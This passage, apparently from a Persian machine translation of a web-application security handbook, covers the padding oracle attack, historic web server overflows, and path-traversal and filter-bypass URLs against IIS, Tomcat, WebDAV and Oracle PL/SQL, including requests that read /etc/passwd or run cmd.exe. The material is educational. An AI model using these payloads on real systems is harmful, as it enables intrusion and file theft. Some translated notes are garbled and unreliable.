شود.) مهاجم می‌تواند از این شرط خطا استفاده کند: در نهایت به مقداری ضربه می‌زند که وقتی XOR با آخرین بایت متن رمز شده، نتیجه را در cipher می‌کند. در این مرحله مقدار متن روشن آخرین بایت y را می توان تعیین کرد، زیرا:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">x XOR y = 0x01</code></pre></div>
+<p>بنابراین ما فقط مقدار x را تعیین کردیم.</p>
+<p>همین فرآیند روی بایت دوم به آخر در متن رمزی کار می کند. این بار، مهاجم (با دانستن مقدار y) مقدار x را انتخاب می کند که آخرین بایت برای آن به صورت 0x02 رمزگشایی می شود. سپس همان فرآیند افزایشی را روی کاراکتر دوم به آخر در بردار مقداردهی اولیه انجام می دهد و 500 دریافت می کند.</p>
+<p>پیام های خطای سرور داخلی تا زمانی که آخرین بایت رمزگشایی 0x02 شود. در این مرحله دو بایت 0x02 در انتهای پیام قرار دارد که معادل padding معتبر است و هیچ خطایی برگردانده نمی شود. سپس این فرآیند می‌تواند به صورت بازگشتی در تمام بیت‌های بلوک مورد نظر، و سپس در بلوک متن رمزی زیر، از طریق تمام بلوک‌های پیام اعمال شود.</p>
+<p>به این ترتیب، مهاجم می تواند کل پیام را رمزگشایی کند. جالب اینجاست که همین مکانیسم به مهاجم اجازه می دهد پیامی را رمزگذاری کند. هنگامی که یک رشته متن ساده را بازیابی کردید، می توانید IV را تغییر دهید تا رشته متن ساده دلخواه شما تولید شود. یکی از بهترین اهداف ScriptResource.axd است. آرگومان d ScriptResource یک نام فایل رمزگذاری شده است. مهاجمی که نام فایل web.config را انتخاب می‌کند، به فایل واقعی ارائه می‌شود، زیرا ASP.NET محدودیت‌های عادی اعمال شده توسط IIS در ارائه فایل را دور می‌زند. به عنوان مثال:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">https://mdsec.net/ScriptResource.axd?d=SbXSD3uTnhYsK4gMD8fL84_mHPC5jJ7lf
+dnr1_WtsftZiUOZ6IXYG8QCXW86UizF0&amp;t=632768953157700078</code></pre></div>
+<blockquote class="md-quote"><p>N O T E این حمله به طور کلی برای هر رمزگذاری CBC با استفاده از PKCS #5 اعمال می شود</p></blockquote>
+<blockquote class="md-quote"><p>بالشتک. در ابتدا در سال 2002 مورد بحث قرار گرفت، اگرچه دات نت یک تار اول است.</p></blockquote>
+<blockquote class="md-quote"><p>دریافت کنید زیرا از این نوع padding برای نشانه‌های جلسه، ViewState و</p></blockquote>
+<blockquote class="md-quote"><p>ScriptResource.axd. مقاله اصلی را می توان در www.iacr.org/ یافت</p></blockquote>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">archive/eurocrypt2002/23320530/cbc02_e02d.pdf.</code></pre></div>
+<blockquote class="md-quote"><p>W A R N I N G "هرگز الگوریتم های رمزنگاری خود را رول نکنید" اغلب یک پرتاب است.</p></blockquote>
+<blockquote class="md-quote"><p>نظر دور بر اساس خرد دریافت شده. با این حال، حمله کمی تلنگر</p></blockquote>
+<blockquote class="md-quote"><p>شرح داده شده در فصل 7 و حمله اوراکل padding که هر دو را نشان داد</p></blockquote>
+<blockquote class="md-quote"><p>چگونه می توان از ناهنجاری های به ظاهر کوچک برای تولید کاتا استفاده کرد</p></blockquote>
+<blockquote class="md-quote"><p>نتایج استروفی بنابراین هرگز الگوریتم های رمزنگاری خود را رول نکنید.</p></blockquote>
+<blockquote class="md-quote"><p>آن را امتحان کنید!</p></blockquote>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">http://mdsec.net/private/</code></pre></div>
+<h2 id="sec-11">آسیب پذیری های مدیریت حافظه</h2>
+<p>سرریز بافر یکی از جدی ترین نقص هایی است که می تواند بر هر نوع نرم افزاری تأثیر بگذارد، زیرا معمولاً به مهاجم اجازه می دهد تا کنترل اجرا را در فرآیند آسیب پذیر به دست بگیرد (به فصل 16 مراجعه کنید). دستیابی به اجرای کد دلخواه در یک وب سرور معمولاً مهاجم را قادر می سازد تا هر برنامه ای را که میزبانی می کند به خطر بیاندازد.</p>
+<p>بخش های زیر نمونه کوچکی از سرریزهای بافر وب سرور را ارائه می دهند. آنها فراگیر بودن این نقص را نشان می دهند که در طیف گسترده ای از محصولات و اجزای وب سرور ایجاد شده است.</p>
+<h3 id="sec-11-1">Apache mod_isapi نشانگر آویزان</h3>
+<p>در سال 2010 نقصی پیدا شد که به موجب آن mod_isapi آپاچی می‌توانست در هنگام مواجهه با خطا از حافظه خارج شود. نشانگرهای تابع مربوطه در حافظه باقی می مانند و زمانی که به توابع ISAPI مربوطه ارجاع داده می شوند، می توان آنها را فراخوانی کرد و به بخش های دلخواه حافظه دسترسی پیدا کرد.</p>
+<p>برای اطلاعات بیشتر در مورد این نقص، به www.senseofsecurity.com.au/ مراجعه کنید.</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">advisories/SOS-10-002.</code></pre></div>
+<h3 id="sec-11-2">برنامه های افزودنی Microsoft IIS ISAPI</h3>
+<p>نسخه های 4 و 5 مایکروسافت IIS حاوی طیف وسیعی از پسوندهای ISAPI بودند که به طور پیش فرض فعال بودند. چندین مورد از این موارد حاوی سرریزهای بافر بودند، مانند پسوند پروتکل چاپ اینترنتی و پسوند Index Server، که هر دو در سال 2001 کشف شدند. این نقص‌ها مهاجم را قادر می‌سازد تا کد دلخواه را در زمینه سیستم محلی اجرا کند و در نتیجه کل رایانه را کاملاً در معرض خطر قرار دهد. این نقص‌ها همچنین به کرم‌های Nimda و Code Red اجازه تکثیر و شروع به گردش دادند. بولتن های زیر مایکروسافت TechNet این نقص ها را شرح می دهند:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">• www.microsoft.com/technet/security/bulletin/MS01-023.mspx
+• www.microsoft.com/technet/security/bulletin/MS01-033.mspx</code></pre></div>
+<blockquote class="md-quote"><p>هفت سال بعد</p></blockquote>
+<p>یک نقص دیگر در سرویس IPP در سال 2008 یافت شد. این بار، اکثر نسخه های مستقر IIS در ویندوز 2003 و 2008 بلافاصله آسیب پذیر نبودند زیرا برنامه افزودنی به طور پیش فرض غیرفعال است. مشاوره ارسال شده توسط</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">Microsoft can be found at www.microsoft.com/technet/security/bulletin/
+ms08-062.mspx.</code></pre></div>
+<h3 id="sec-11-3">سرریز رمزگذاری خرد شده آپاچی</h3>
+<p>یک سرریز بافر ناشی از یک خطای امضای عدد صحیح در سرور وب آپاچی در سال 2002 کشف شد. کد آسیب‌دیده در بسیاری از محصولات سرور وب دیگر استفاده شده بود، که آنها نیز تحت تأثیر قرار گرفتند. برای جزئیات بیشتر به www</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">.securityfocus.com/bid/5033/discuss.</code></pre></div>
+<blockquote class="md-quote"><p>هشت سال بعد</p></blockquote>
+<p>در سال 2010، هنگام مدیریت کدگذاری تکه‌ای در پاسخ‌های HTTP، یک سرریز عدد صحیح در mod_proxy آپاچی پیدا شد. نوشتن از این آسیب پذیری می تواند باشد</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">found at www.securityfocus.com/bid/37966.</code></pre></div>
+<blockquote class="md-quote"><p>WebDAV سرریز می کند</p></blockquote>
+<p>یک سرریز بافر در یکی از اجزای اصلی سیستم عامل ویندوز در سال 2003 کشف شد. این باگ می تواند از طریق بردارهای حمله مختلف مورد سوء استفاده قرار گیرد، که مهم ترین آنها برای بسیاری از مشتریان پشتیبانی WebDAV تعبیه شده در IIS 5 بود. این آسیب پذیری در زمان ایجاد یک اصلاحیه به طور فعال در طبیعت مورد سوء استفاده قرار می گرفت. جزئیات این آسیب پذیری در www.microsoft آمده است</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">.com/technet/security/bulletin/MS03-007.mspx.</code></pre></div>
+<blockquote class="md-quote"><p>هفت سال بعد</p></blockquote>
+<p>پیاده‌سازی WebDAV آسیب‌پذیری‌هایی را در طیف وسیعی از وب سرورها معرفی کرده است.</p>
+<p>در سال 2010، کشف شد که یک مسیر بسیار طولانی در یک درخواست OPTIONS باعث سرریزی در وب سرور سیستم جاوا Sun's شده است. می توانید در مورد بیشتر بخوانید</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">this at www.exploit-db.com/exploits/14287/.</code></pre></div>
+<p>یک مشکل دیگر سرریز بافر از سال 2009 در افزونه mod_dav آپاچی گزارش شد. جزئیات بیشتر را می توانید در http://cve.mitre.org/cgi-bin/cvename بیابید</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">.cgi?name=CVE-2010-1452.</code></pre></div>
+<h2 id="sec-12">رمزگذاری و متعارف سازی</h2>
+<p>همانطور که در فصل 3 توضیح داده شد، طرح های مختلفی وجود دارد که به کاراکترها و محتوای ویژه اجازه می دهد تا برای انتقال ایمن از طریق HTTP کدگذاری شوند. قبلاً دیده‌اید که در زمینه چندین نوع آسیب‌پذیری برنامه‌های وب، چگونه یک مهاجم می‌تواند از این طرح‌ها برای فرار از بررسی اعتبارسنجی ورودی و انجام سایر حملات استفاده کند.</p>
+<p>اشکالات رمزگذاری در بسیاری از انواع نرم افزارهای سرور کاربردی ایجاد شده است. آنها تهدیدی ذاتی در شرایطی هستند که داده های ارائه شده توسط کاربر توسط چندین لایه با استفاده از فناوری های مختلف پردازش می شود. یک درخواست وب معمولی ممکن است توسط وب سرور، پلت فرم برنامه، API های مدیریت شده و مدیریت نشده مختلف، سایر اجزای نرم افزار و سیستم عامل زیربنایی انجام شود. اگر مؤلفه‌های مختلف یک طرح رمزگذاری را به روش‌های مختلف مدیریت کنند، یا رمزگشایی یا تفسیر اضافی داده‌هایی را انجام دهند که قبلاً تا حدی پردازش شده‌اند، این واقعیت اغلب می‌تواند برای دور زدن فیلترها یا ایجاد رفتارهای غیرعادی دیگر مورد سوء استفاده قرار گیرد.</p>
+<p>پیمایش مسیر یکی از رایج‌ترین آسیب‌پذیری‌هایی است که می‌توان از طریق یک نقص متعارف از آن سوء استفاده کرد، زیرا همیشه شامل ارتباط با سیستم عامل است. فصل 10 توضیح می‌دهد که چگونه آسیب‌پذیری‌های پیمایش مسیر می‌توانند در برنامه‌های کاربردی وب ایجاد شوند. همین نوع مشکلات در انواع متعددی از نرم افزارهای وب سرور نیز به وجود آمده است که مهاجم را قادر می سازد تا فایل های دلخواه خارج از ریشه وب را بخواند یا بنویسد.</p>
+<h3 id="sec-12-1">پیمایش مسیر سرور آی دیسک اپل</h3>
+<p>Apple iDisk Server یک سرویس ذخیره سازی همگام سازی ابری محبوب است. در سال 2009، جرمی ریچاردز متوجه شد که در برابر پیمایش دایرکتوری آسیب پذیر است.</p>
+<p>یک کاربر iDisk دارای ساختار دایرکتوری است که شامل یک دایرکتوری عمومی است که محتویات آن عمداً برای کاربران اینترنت احراز هویت نشده قابل دسترسی است. ریچاردز دریافت که محتوای دلخواه را می‌توان از بخش‌های خصوصی iDisk کاربر با استفاده از کاراکترهای یونیکد که از پوشه عمومی عبور می‌کنند برای دسترسی به فایل خصوصی بازیابی کرد:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">http://idisk.mac.com/Jeremy.richards-Public/%2E%2E%2FPRIVATE.txt?disposition=
+download+8300</code></pre></div>
+<p>یک امتیاز اضافی این بود که ابتدا یک درخواست WebDAV PROPFIND برای فهرست کردن محتویات iDisk صادر شد:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">http</span></div><pre><code class="language-http">POST /Jeremy.richards-Public/&lt;strong&gt;%2E%2E%2F/&lt;strong&gt;?webdav-method=
+PROPFIND
+...</code></pre></div>
+<h3 id="sec-12-2">وب سرور Ruby WEBrick</h3>
+<p>WEBrick یک وب سرور ارائه شده به عنوان بخشی از روبی است. مشخص شد که در برابر یک نقص پیمایش ساده از این شکل آسیب پذیر است:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">http://[server]:[port]/..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c/boot.ini</code></pre></div>
+<p>برای اطلاعات بیشتر در مورد این نقص، به www.securityfocus.com/bid/28123 مراجعه کنید.</p>
+<h3 id="sec-12-3">پیمایش دایرکتوری وب سرور جاوا</h3>
+<p>این نقص پیمایش مسیر از این واقعیت سوء استفاده کرد که JVM UTF-8 را رمزگشایی نکرد. وب سرورهای نوشته شده در جاوا و با استفاده از نسخه های آسیب پذیر JVM شامل Tomcat بود و محتوای دلخواه را می توان با استفاده از UTF-8 رمزگذاری شده ../ توالی ها بازیابی کرد:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">http://www.target.com/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/etc/passwd</code></pre></div>
+<p>برای اطلاعات بیشتر در مورد این نقص، به http://tomcat.apache.org مراجعه کنید</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">/security-6.html.</code></pre></div>
+<h3 id="sec-12-4">آسیب پذیری فهرست دایرکتوری Allaire JRun</h3>
+<p>در سال 2001، آسیب‌پذیری در Allaire JRun یافت شد که مهاجم را قادر می‌سازد تا فهرست‌های دایرکتوری را حتی در فهرست‌های حاوی یک فایل پیش‌فرض مانند index.html بازیابی کند. یک فهرست را می توان با استفاده از URLهایی به شکل زیر بازیابی کرد:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">https://wahh-app.com/dir/%3f.jsp</code></pre></div>
+<p>%3f یک علامت سوال رمزگذاری شده با URL است که معمولاً برای نشان دادن شروع رشته پرس و جو استفاده می شود. مشکل به این دلیل به وجود آمد که تجزیه کننده URL اولیه %3f را به عنوان نشانگر رشته پرس و جو تفسیر نکرد. با در نظر گرفتن نشانی اینترنتی که به .jsp ختم می‌شود، سرور درخواست را به مؤلفه‌ای ارسال می‌کند که درخواست‌های فایل‌های JSP را رسیدگی می‌کند. سپس این مؤلفه %3f را رمزگشایی کرد، آن را به عنوان شروع رشته پرس و جو تفسیر کرد، دریافت که URL پایه به دست آمده یک فایل JSP نیست و فهرست دایرکتوری را برگرداند. جزئیات بیشتر را می توان در یافت</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">www.securityfocus.com/bid/3592.</code></pre></div>
+<blockquote class="md-quote"><p>هشت سال بعد</p></blockquote>
+<p>در سال 2009، آسیب‌پذیری بسیار کم‌تری در Jetty در رابطه با پیمایش دایرکتوری در موقعیت‌هایی که نام دایرکتوری به علامت سؤال ختم می‌شد، اعلام شد. راه حل این بود که ? به عنوان %3f. جزئیات می تواند باشد</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">found at https://www.kb.cert.org/vuls/id/402580.</code></pre></div>
+<blockquote class="md-quote"><p>آسیب پذیری های پیمایش مسیر یونیکد مایکروسافت IIS</p></blockquote>
+<p>دو آسیب‌پذیری مرتبط در سرور مایکروسافت IIS در سال‌های 2000 و 2001 شناسایی شد. برای جلوگیری از حملات پیمایش مسیر، IIS درخواست‌های حاوی دنباله نقطه-نقطه-اسلش را در هر دو شکل تحت اللفظی و کد URL آن بررسی کرد. اگر درخواستی حاوی این عبارات نبود، برای پردازش بیشتر پذیرفته شد. با این حال، سرور سپس مقداری متعارف سازی اضافی را روی URL درخواستی انجام داد، که مهاجم را قادر می‌سازد تا فیلتر را دور بزند و باعث شود سرور توالی‌های پیمایش را پردازش کند.</p>
+<p>در اولین آسیب‌پذیری، یک مهاجم می‌تواند اشکال مختلف رمزگذاری شده Unicodeencod شده غیرقانونی از دنباله نقطه-نقطه-اسلش، مانند ..%c0%af را ارائه کند. این عبارت با فیلترهای اولیه IIS مطابقت نداشت، اما پردازش بعدی کدگذاری غیرقانونی را تحمل کرد و آن را به یک دنباله پیمایش تحت اللفظی تبدیل کرد. این یک مهاجم را قادر می‌سازد تا از ریشه وب خارج شود و دستورات دلخواه را با URLهایی مانند زیر اجرا کند:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">https://wahh-app.com/scripts/..%c0%af..%c0%af..%c0%af..%c0%af..%c0%af../
+winnt/system32/cmd.exe?/c+dir+c:\</code></pre></div>
+<p>در آسیب‌پذیری دوم، یک مهاجم می‌تواند فرم‌های کدگذاری شده دوگانه از دنباله نقطه-نقطه-اسلش مانند ..%255c را ارائه کند. باز هم، این عبارت با فیلترهای IIS مطابقت نداشت، اما پردازش بعدی یک رمزگشایی اضافی از ورودی انجام داد و در نتیجه آن را به یک دنباله پیمایش تحت اللفظی تبدیل کرد. این یک حمله جایگزین با URL هایی مانند زیر را فعال کرد:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">https://wahh-app.com/scripts/..%255c..%255c..%255c..%255c..%255c..
+%255cwinnt/system32/cmd.exe?/c+dir+c:\</code></pre></div>
+<p>جزئیات بیشتر در مورد این آسیب پذیری ها را می توانید در اینجا بیابید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">• www.microsoft.com/technet/security/bulletin/MS00-078.mspx
+• www.microsoft.com/technet/security/bulletin/MS01-026.mspx</code></pre></div>
+<blockquote class="md-quote"><p>نه سال بعد</p></blockquote>
+<p>اهمیت پایدار آسیب‌پذیری‌های رمزگذاری و متعارف‌سازی در نرم‌افزار وب سرور را می‌توان در ظهور مجدد آسیب‌پذیری مشابه IIS، این بار در WebDAV، در سال 2009 مشاهده کرد. یک فایل محافظت شده توسط IIS را می‌توان با قرار دادن یک رشته %c0%af در URL دانلود کرد. IIS به این منبع دسترسی می دهد زیرا به نظر نمی رسد درخواستی برای فایل محافظت شده باشد. اما رشته سرکش بعداً از درخواست حذف می شود:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">http</span></div><pre><code class="language-http">GET /prote%c0%afcted/protected.zip HTTP/1.1
+Translate: f
+Connection: close
+Host: wahh-app.net</code></pre></div>
+<p>هدر Translate: f تضمین می کند که این درخواست توسط افزونه WebDAV مدیریت می شود. حمله مشابه را می توان مستقیماً در یک درخواست WebDAV با استفاده از موارد زیر انجام داد:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">PROPFIND /protec%c0%afted/ HTTP/1.1
+Host: wahh-app.net
+User-Agent: neo/0.12.2
+Connection: TE
+TE: trailers
+Depth: 1
+Content-Length: 288
+Content-Type: application/xml
+&lt;?xml version=”1.0” encoding=”utf-8”?&gt;
+&lt;propfind xmlns=”DAV:”&gt;&lt;prop&gt;
+&lt;getcontentlength xmlns=”DAV:”/&gt;
+&lt;getlastmodified xmlns=”DAV:”/&gt;
+&lt;executable xmlns=”http://apache.org/dav/props/”/&gt;
+&lt;resourcetype xmlns=”DAV:”/&gt;
+&lt;checked-in xmlns=”DAV:”/&gt;
+&lt;checked-out xmlns=”DAV:”/&gt;
+&lt;/prop&gt;&lt;/propfind&gt;
+For more information, see www.securityfocus.com/bid/34993/.</code></pre></div>
+<h3 id="sec-12-5">Oracle PL/SQL Exclusion List Bypass</h3>
+<p>عملکرد پیش‌فرض خطرناکی را که از طریق دروازه PL/SQL Oracle قابل دسترسی بود را به یاد بیاورید. برای رفع این مشکل، Oracle فهرست محرومیت PL/SQL را ایجاد کرد که دسترسی به بسته هایی را که نام آنها با عبارات خاصی شروع می شود، مانند OWA و SYS مسدود می کند.</p>
+<p>بین سال‌های 2001 و 2007، دیوید لیچفیلد یک سری از مسیرهای بای‌پس را برای فهرست حذف PL/SQL کشف کرد. در اولین آسیب‌پذیری، فیلتر را می‌توان با قرار دادن فضای خالی (مانند خط جدید، فاصله یا تب) قبل از نام بسته دور زد:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">https://wahh-app.com/pls/dad/%0ASYS.package.procedure</code></pre></div>
+<p>این فیلتر را دور می زند و پایگاه داده back-end فضای خالی را نادیده می گیرد و باعث می شود بسته خطرناک اجرا شود.</p>
+<p>در آسیب‌پذیری دوم، فیلتر را می‌توان با جایگزین کردن حرف Y با %FF که نشان‌دهنده کاراکتر ÿ است دور زد:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">https://wahh-app.com/pls/dad/S%FFS.package.procedure</code></pre></div>
+<p>این فیلتر را دور می زند و پایگاه داده back-end کاراکتر را به یک استاندارد Y متعارف می کند و در نتیجه بسته خطرناک را فراخوانی می کند.</p>
+<p>در آسیب‌پذیری سوم، فیلتر را می‌توان با قرار دادن یک عبارت مسدود شده در دو علامت نقل قول دور زد:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">https://wahh-app.com/pls/dad/”SYS”.package.procedure</code></pre></div>
+<p>این فیلتر را دور می زند و پایگاه داده back-end نام بسته های نقل شده را تحمل می کند، به این معنی که بسته خطرناک فراخوانی می شود.</p>
+<p>در آسیب‌پذیری چهارم، فیلتر را می‌توان با استفاده از براکت‌های زاویه برای قرار دادن برچسب goto برنامه‌نویسی قبل از عبارت مسدود شده دور زد:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">https://wahh-app.com/pls/dad/&lt;&lt;FOO&gt;&gt;SYS.package.procedure</code></pre></div>
+<p>این فیلتر را دور می زند. پایگاه داده back-end برچسب goto را نادیده می گیرد و بسته خطرناک را اجرا می کند.</p>
+<p>هر یک از این آسیب‌پذیری‌های مختلف به این دلیل به وجود می‌آیند که فیلتر جلویی توسط یک جزء بر اساس تطبیق الگوی ساده مبتنی بر متن انجام می‌شود. پردازش بعدی توسط یک جزء متفاوت انجام می شود که از قوانین خاص خود برای تفسیر اهمیت نحوی و معنایی ورودی پیروی می کند. هر گونه تفاوت بین دو مجموعه قوانین ممکن است فرصتی برای مهاجم فراهم کند تا ورودی هایی را ارائه دهد که با الگوهای استفاده شده در فیلتر مطابقت ندارد اما پایگاه داده به گونه ای تفسیر می کند که بسته مورد نظر مهاجم فراخوانی می شود. از آنجایی که پایگاه داده اوراکل بسیار کاربردی است، فضای کافی برای بروز تفاوت هایی از این دست وجود دارد.</p>
+<p>اطلاعات بیشتر در مورد این آسیب پذیری ها را می توانید در اینجا بیابید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">• www.securityfocus.com/archive/1/423819/100/0/threaded</code></pre></div>
+<ul><li><span class="li-text">کتاب راهنمای اوراکل هکر نوشته دیوید لیچفیلد (وایلی، 2007)</span></li></ul>
+<blockquote class="md-quote"><p>هفت سال بعد</p></blockquote>
+<p>مشکلی در سال 2008 در سرور پورتال (بخشی از سرور برنامه Oracle) کشف شد. مهاجمی با مقدار کوکی شناسه جلسه که به %0A ختم می‌شود، می‌تواند از بررسی پیش‌فرض احراز هویت اولیه عبور کند.</p>
+<h2 id="sec-13">پیدا کردن ایرادات وب سرور</h2>
+<p>اگر خوش شانس باشید، وب سرور مورد نظر شما ممکن است حاوی برخی از آسیب پذیری های واقعی باشد که در این فصل توضیح داده شده است. با این حال، به احتمال زیاد، به یک سطح جدیدتر وصله شده است، و شما باید به دنبال چیزی نسبتاً جدید یا کاملاً جدید باشید که با آن به سرور حمله کنید.</p>
+<p>یک نقطه شروع خوب هنگام جستجوی آسیب‌پذیری‌ها در یک محصول خارج از قفسه مانند وب سرور، استفاده از یک ابزار اسکن خودکار است. بر خلاف برنامه‌های کاربردی وب، که معمولاً به‌صورت سفارشی ساخته می‌شوند، تقریباً همه استقرار سرورهای وب از نرم‌افزار شخص ثالثی استفاده می‌کنند که به همان روشی که افراد بی‌شماری قبلاً انجام داده‌اند، نصب و پیکربندی شده‌اند. در این شرایط، اسکنرهای خودکار می توانند با ارسال تعداد زیادی از درخواست های دستکاری شده و نظارت بر امضاهایی که وجود آسیب پذیری های شناخته شده را نشان می دهند، در مکان یابی سریع میوه های کم آویزان کاملاً مؤثر باشند. Nessus یک اسکنر آسیب پذیری رایگان عالی است و جایگزین های تجاری مختلفی در دسترس است.</p>
+<p>علاوه بر اجرای ابزارهای اسکن، همیشه باید تحقیقات خود را در مورد نرم افزار مورد حمله انجام دهید. با منابعی مانند Security Focus، OSVDB، و لیست های پستی Bugtraq و Full Disclosure مشورت کنید تا جزئیات آسیب پذیری های اخیراً کشف شده را که ممکن است در هدف شما برطرف نشده باشد، بیابید. همیشه پایگاه داده Exploit و Metasploit را بررسی کنید تا ببینید آیا کسی کار را برای شما انجام داده و اکسپلویت مربوطه را نیز ایجاد کرده است. URL های زیر باید کمک کنند:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">• www.exploit-db.com
+• www.metasploit.com/
+• www.grok.org.uk/full-disclosure/
+• http://osvdb.org/search/advsearch</code></pre></div>
+<p>باید بدانید که برخی از محصولات برنامه وب شامل یک وب سرور منبع باز مانند Apache یا Jetty به عنوان بخشی از نصب خود هستند. به‌روزرسانی‌های امنیتی برای این سرورهای همراه ممکن است کندتر اعمال شوند، زیرا مدیران ممکن است سرور را به‌عنوان بخشی از برنامه نصب‌شده ببینند، نه به‌عنوان بخشی از زیرساختی که مسئول آن هستند. اعمال به روز رسانی مستقیم به جای منتظر ماندن برای پچ فروشنده برنامه نیز احتمالاً قراردادهای پشتیبانی را باطل می کند. بنابراین، انجام برخی تست‌ها و تحقیقات دستی روی نرم‌افزار ممکن است در شناسایی عیوبی که یک اسکنر خودکار ممکن است از دست بدهد، بسیار موثر باشد.</p>
+<p>در صورت امکان، باید نصب محلی نرم افزار مورد حمله را در نظر بگیرید و آزمایش خود را برای یافتن آسیب پذیری های جدیدی که کشف نشده یا به طور گسترده منتشر نشده اند انجام دهید.</p>
+<h2 id="sec-14">امنیت نرم افزار وب سرور</h2>
+<p>تا حدودی، سازمانی که یک محصول وب سرور شخص ثالث را به کار می گیرد، ناگزیر سرنوشت خود را در دستان فروشنده نرم افزار قرار می دهد. با این وجود، یک سازمان آگاه به امنیت می تواند کارهای زیادی برای محافظت از خود در برابر آسیب پذیری های نرم افزاری که در این فصل توضیح داده شده است انجام دهد.</p>
+<h3 id="sec-14-1">نرم افزار با سابقه خوب را انتخاب کنید</h3>
+<p>همه محصولات نرم افزاری و فروشندگان یکسان ایجاد نمی شوند. نگاهی به تاریخچه اخیر محصولات مختلف سرور، تفاوت‌های مشخصی را در میزان آسیب‌پذیری‌های جدی یافت شده، زمان صرف شده توسط فروشندگان برای رفع آنها و انعطاف‌پذیری اصلاحات منتشر شده برای آزمایش‌های بعدی توسط محققان نشان می‌دهد. قبل از انتخاب نرم افزار وب سرور برای استقرار، باید این تفاوت ها را بررسی کنید و در نظر بگیرید که اگر سازمان شما از هر نوع نرم افزار مورد نظر شما استفاده می کرد، در سال های اخیر چگونه عمل می کرد.</p>
+<h3 id="sec-14-2">وصله های فروشنده را اعمال کنید</h3>
